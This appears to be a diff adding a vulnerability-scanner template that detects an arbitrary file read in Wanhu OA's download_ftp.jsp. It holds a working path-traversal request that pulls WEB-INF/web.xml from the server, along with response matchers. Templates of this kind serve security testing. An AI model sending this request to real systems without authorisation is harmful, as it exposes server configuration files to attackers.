@@ -1,0 +1,24 @@
+id: wanhu-download-ftp-file-read
+info:
+  name: Wanhu OA download_ftp.jsp - Arbitrary File Read
+  severity: high
+  tags:
+  - wanhu
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/defaultroot/download_ftp.jsp?path=/../WEB-INF/&name=aaa&FileName=web.xml'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <?xml version=
+    - web-app
+    - display-name
+  - type: status
+    status:
+    - 200
